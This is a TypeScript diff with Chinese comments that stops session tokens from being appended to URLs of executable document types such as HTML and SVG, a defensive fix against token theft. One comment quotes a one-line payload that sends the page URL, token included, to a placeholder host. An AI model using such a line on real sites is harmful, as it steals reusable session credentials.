@@ -67,6 +67,16 @@ export function getToken(): string | null {
 }
 
 /**
+ * 顶层打开就会执行脚本的文档类型。
+ *
+ * 这些地址**绝不能**带令牌：浏览器把它们当文档渲染时，里面的 JS 读一下
+ * `location.search` 就把 `?token=` 拿走了（一句 `new Image().src='//x/?'+location.href`
+ * 即可外带），等于把一枚 24h 有效、可复用的会话凭证交给了课件作者。
+ * `.svg` 尤其危险 —— 文件中心里教师可上传，管理员点一下「下载」就在自己会话里执行。
+ */
+const EXECUTABLE_DOC_RE = /\.(?:html?|xhtml|svg|svgz|xml|mht|mhtml)$/i;
+
+/**
  * 给「需要登录才能取到的文件/图片 URL」补上令牌。
  *
  * `<img>` / `<a download>` / CSS `background: url()` 都不会带 Authorization 头，
@@ -74,9 +84,14 @@ export function getToken(): string | null {
  * 直接挂 src 必然 401 —— 首页头像与画像页因此整片破图。
  * 后端中间件支持 ?token= 回落（与各 WebSocket 同一口径），故在此统一拼接。
  * 空值、已带 token 的地址原样返回。
+ *
+ * 例外：可执行文档（HTML/SVG/XML…）不拼令牌，同源请求靠 HttpOnly Cookie 鉴权即可。
+ * 这样即便某天它又被 inline 打开，恶意脚本也拿不到可复用的令牌，最多在当前会话里代操作。
  */
-export function authedFileUrl(url: string | null | undefined): string {
+export function authedFileUrl(url: string | null | undefined, opts?: { withToken?: boolean }): string {
   if (!url) return '';
+  const bare = url.split(/[?#]/)[0];
+  if (opts?.withToken !== true && EXECUTABLE_DOC_RE.test(bare)) return url;
   const token = getToken();
   if (!token || /[?&]token=/.test(url)) return url;
   const sep = url.includes('?') ? '&' : '?';
